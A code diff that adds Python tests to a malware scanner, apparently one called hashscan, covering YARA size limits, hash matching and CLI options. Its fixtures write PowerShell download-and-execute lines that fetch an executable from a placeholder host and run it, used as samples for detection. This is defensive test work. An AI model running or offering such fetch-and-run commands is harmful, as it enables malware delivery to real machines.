@@ -152,3 +152,28 @@ def test_script_que_baixa_e_executa_continua_marcado(engine, tmp_path):
     f.write_text("# ModuleVersion citado num comentário não basta\\n"
                  "Invoke-WebRequest https://e.invalid/a.exe -OutFile a.exe\\nStart-Process a.exe")
     assert "download_execute.Script_Download_And_Execute" in {x["rule"] for x in engine.scan_file(f)}
+
+
+def test_yara_pula_arquivo_grande_mas_hash_continua(tmp_path):
+    """ISO/zip de vários GB estouravam o tempo do YARA; agora passam só pelo hash."""
+    import hashlib
+    from hashscan.db import HashDB
+    pasta = tmp_path / "p"
+    pasta.mkdir()
+    grande = pasta / "grande.iso"
+    grande.write_bytes(b"Invoke-WebRequest x -OutFile a.exe\nStart-Process a.exe\n" + b"\0" * 2048)
+    with HashDB(tmp_path / "h.db") as db:
+        db.add_many([hashlib.sha256(grande.read_bytes()).hexdigest()], "teste")
+        rep = scan(pasta, hash_db=db, yara=YaraEngine(max_size=1024))
+    f = rep.files[0]
+    assert [x["type"] for x in f.findings] == ["hash"]  # YARA não rodou, hash sim
+    assert rep.skipped == []
+    assert YaraEngine(max_size=None).accepts(10**12)
+
+
+def test_cli_yara_max_size(tmp_path):
+    f = tmp_path / "x.ps1"
+    f.write_text("Invoke-WebRequest https://e.invalid/a -OutFile a.exe\nStart-Process a.exe")
+    assert main(["scan", str(f), "-q", "--yara-max-size", "10"]) == 0
+    assert main(["scan", str(f), "-q", "--yara-max-size", "0"]) == 1
+    assert main(["scan", str(f), "-q", "-j", "1", "--yara-max-size", "10"]) == 0
